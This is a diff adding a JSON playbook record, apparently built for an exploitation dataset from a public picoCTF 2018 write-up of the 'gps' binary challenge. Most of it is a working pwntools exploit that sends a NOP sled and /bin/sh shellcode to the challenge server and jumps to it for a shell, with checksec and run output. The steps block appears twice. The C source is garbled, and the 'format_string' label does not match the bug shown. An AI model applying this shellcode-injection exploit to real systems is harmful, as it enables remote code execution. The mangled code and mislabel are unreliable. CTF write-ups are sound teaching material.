@@ -1,0 +1,159 @@
+{
+  "id": "dvd848-ctfs-66b00114739f",
+  "technique_id": "TECH-4A1DC50E6E350181",
+  "name": "gps",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "format_string",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "You got really lost in the wilderness, with nothing but your trusty gps. Can you find your way back to a shell and get the flag?",
+  "concept": "You got really lost in the wilderness, with nothing but your trusty gps. Can you find your way back to a shell and get the flag?",
+  "objective": "Reproduce the documented solution for gps and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/gps.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2018_picoCTF/gps.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:53:37.196201+00:00",
+    "content_sha256": "e3bc67bc67819bcd72d2d778c06d92085f02f96a04267edd832634dbcebcabce",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "44b74c3afe4293da592de1d09c643e7f5654978f5a398f8640efe2492bd6db02",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/gps.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/gps.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:53:37.196234+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "gps",
+      "format_string",
+      "picoCTF"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "You got really lost in the wilderness, with nothing but your trusty gps. Can you find your way back to a shell and get the flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n\n#define GPS_ACCURACY 1337\n\ntypedef void (fn_t)(void);\n\nvoid initialize() {\n    printf(\"GPS Initializing\");\n    for (int i = 0; i  \");\n    fgets(buffer, sizeof(buffer), stdin);\n\n    fn_t *location;\n\n    printf(\"Where do we start?\\n> \");\n    scanf(\"%p\", (void**) &location);\n\n    location();\n    return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The program reads user input into a local buffer, then jumps to a location of our choice. We need to use this to get a shell. Running the program through checksec, we get the following: NX is disabled, so we can execute from the stack. It's easy to feed the program with shellcode, since it simply asks for input. Now we just need to find a way to jump to our shellcode. We know the approximate location of the buffer on the stack, since we are given the location of a local variable in query_positio",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport re\n\ncontext(arch='amd64', os='linux', bits = '64')\n#context.log_level=\"debug\"\n\nBUF_LEN = 0x1000 - 5\nGPS_ACCURACY = 1337\n\nnop = asm(shellcraft.nop())\nshellcode = pwnlib.shellcraft.amd64.linux.sh()\nsc_asm = asm(shellcode)\nlog.info(\"Shellcode: {}\".format(shellcode))\nlog.info(\"Length of shellcode: {}\".format(len(sc_asm)))\n\npayload = nop * (BUF_LEN - len(sc_asm)) + sc_asm\n\np = remote(\"2018shell3.picoctf.com\", 58896)\nout = p.recvuntil(\"> \")\naddress = re.search(\"Current position: (0x[a-fA-F0-9]+)\", out).group(1)\nlog.info(\"Current position: {}\".format(address))\n\nguess = int(address, 16) + GPS_ACCURACY\n\nlog.info(\"Destination: <REDACTED_FLAG>\".format(guess))\n\np.sendline(payload)\np.recvuntil(\"> \")\np.sendline(format(guess, 'x'))\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/gps# checksec.sh -f gps\nRELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      Symbols         FORTIFY Fortified       Fortifiable  FILE\nPartial RELRO   Canary found      NX disabled   No PIE          No RPATH   No RUNPATH   81 Symbols      Yes     0               4       gps\n...\nroot@kali:/media/sf_CTFs/pico/gps# python exploit.py\n[*] Shellcode:     /* execve(path='/bin///sh', argv=['sh'], envp=0) */\n        /* push '/bin///sh\\x00' */\n        push 0x68\n        mov rax, 0x732f2f2f6e69622f\n        push rax\n        mov rdi, rsp\n        /* push argument array ['sh\\x00'] */\n        /* push 'sh\\x00' */\n        push 0x1010101 ^ 0x6873\n        xor dword ptr [rsp], 0x1010101\n        xor esi, esi /* 0 */\n        push rsi /* null terminate */\n        push 8\n        pop rsi\n        add rsi, rsp\n        push rsi /* 'sh\\x00' */\n        mov rsi, rsp\n        xor edx, edx /* 0 */\n        /* call execve() */\n        push SYS_execve /* 0x3b */\n        pop rax\n        syscall\n[*] Length of shellcode: 48\n[+] Opening connection to 2018shell3.picoctf.com on port 58896: Done\n[*] Current position: 0x7ffd0d92363b\n[*] Destination: 0x7ffd0d923b74",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "You got really lost in the wilderness, with nothing but your trusty gps. Can you find your way back to a shell and get the flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n\n#define GPS_ACCURACY 1337\n\ntypedef void (fn_t)(void);\n\nvoid initialize() {\n    printf(\"GPS Initializing\");\n    for (int i = 0; i  \");\n    fgets(buffer, sizeof(buffer), stdin);\n\n    fn_t *location;\n\n    printf(\"Where do we start?\\n> \");\n    scanf(\"%p\", (void**) &location);\n\n    location();\n    return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The program reads user input into a local buffer, then jumps to a location of our choice. We need to use this to get a shell. Running the program through checksec, we get the following: NX is disabled, so we can execute from the stack. It's easy to feed the program with shellcode, since it simply asks for input. Now we just need to find a way to jump to our shellcode. We know the approximate location of the buffer on the stack, since we are given the location of a local variable in query_positio",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport re\n\ncontext(arch='amd64', os='linux', bits = '64')\n#context.log_level=\"debug\"\n\nBUF_LEN = 0x1000 - 5\nGPS_ACCURACY = 1337\n\nnop = asm(shellcraft.nop())\nshellcode = pwnlib.shellcraft.amd64.linux.sh()\nsc_asm = asm(shellcode)\nlog.info(\"Shellcode: {}\".format(shellcode))\nlog.info(\"Length of shellcode: {}\".format(len(sc_asm)))\n\npayload = nop * (BUF_LEN - len(sc_asm)) + sc_asm\n\np = remote(\"2018shell3.picoctf.com\", 58896)\nout = p.recvuntil(\"> \")\naddress = re.search(\"Current position: (0x[a-fA-F0-9]+)\", out).group(1)\nlog.info(\"Current position: {}\".format(address))\n\nguess = int(address, 16) + GPS_ACCURACY\n\nlog.info(\"Destination: <REDACTED_FLAG>\".format(guess))\n\np.sendline(payload)\np.recvuntil(\"> \")\np.sendline(format(guess, 'x'))\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/gps# checksec.sh -f gps\nRELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      Symbols         FORTIFY Fortified       Fortifiable  FILE\nPartial RELRO   Canary found      NX disabled   No PIE          No RPATH   No RUNPATH   81 Symbols      Yes     0               4       gps\n...\nroot@kali:/media/sf_CTFs/pico/gps# python exploit.py\n[*] Shellcode:     /* execve(path='/bin///sh', argv=['sh'], envp=0) */\n        /* push '/bin///sh\\x00' */\n        push 0x68\n        mov rax, 0x732f2f2f6e69622f\n        push rax\n        mov rdi, rsp\n        /* push argument array ['sh\\x00'] */\n        /* push 'sh\\x00' */\n        push 0x1010101 ^ 0x6873\n        xor dword ptr [rsp], 0x1010101\n        xor esi, esi /* 0 */\n        push rsi /* null terminate */\n        push 8\n        pop rsi\n        add rsi, rsp\n        push rsi /* 'sh\\x00' */\n        mov rsi, rsp\n        xor edx, edx /* 0 */\n        /* call execve() */\n        push SYS_execve /* 0x3b */\n        pop rax\n        syscall\n[*] Length of shellcode: 48\n[+] Opening connection to 2018shell3.picoctf.com on port 58896: Done\n[*] Current position: 0x7ffd0d92363b\n[*] Destination: 0x7ffd0d923b74",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "checksec",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:53:37.595810+00:00",
+  "updated_at": "2026-11-26T14:20:05.438637+00:00"
+}
